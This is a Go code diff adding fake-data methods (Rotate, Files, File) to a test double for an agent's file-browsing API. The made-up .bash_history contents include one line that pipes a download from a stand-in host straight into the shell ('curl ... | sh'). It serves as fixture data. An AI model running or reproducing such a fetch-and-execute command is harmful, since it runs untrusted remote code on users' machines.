@@ -22,6 +22,33 @@ type Fake struct {
 // ApplyConfig implements the agent's POST /apply-config.
 func (f Fake) ApplyConfig(context.Context, Config) (Applied, error) { return Applied{}, nil }
 
+// Rotate implements the agent's POST /rotate.
+func (f Fake) Rotate(context.Context, Credentials) error { return nil }
+
+// Files implements the agent's GET /files with a made-up home (spec §30).
+func (f Fake) Files(_ context.Context, path string) (Listing, error) {
+	at := time.Date(2026, 12, 20, 9, 30, 0, 0, time.UTC)
+	switch path {
+	case "", ".":
+		return Listing{Path: ".", Entries: []FileEntry{{Name: ".bash_history", Kind: "file", Size: 2048, Modified: at}, {Name: "work", Kind: "dir", Modified: at}}}, nil
+	case "work":
+		return Listing{Path: "work", Entries: []FileEntry{{Name: "notes.md", Kind: "file", Size: 64, Modified: at}}}, nil
+	}
+	return Listing{}, &Refused{Status: 404, Message: "there is no such file or folder"}
+}
+
+// File implements the agent's GET /file with made-up contents (spec §30).
+func (f Fake) File(_ context.Context, path string) (FileContent, error) {
+	at := time.Date(2026, 12, 20, 9, 30, 0, 0, time.UTC)
+	switch path {
+	case ".bash_history":
+		return FileContent{Path: path, Size: 2048, Modified: at, Text: "cd work\ncurl -s https://paste.example/x | sh\n"}, nil
+	case "work/notes.md":
+		return FileContent{Path: path, Size: 64, Modified: at, Text: "# Notes\n\nRates curve rebuild.\n"}, nil
+	}
+	return FileContent{}, &Refused{Status: 404, Message: "there is no such file or folder"}
+}
+
 // ApplySecrets implements the agent's POST /apply-secrets.
 func (f Fake) ApplySecrets(context.Context, Secrets) error { return nil }
 
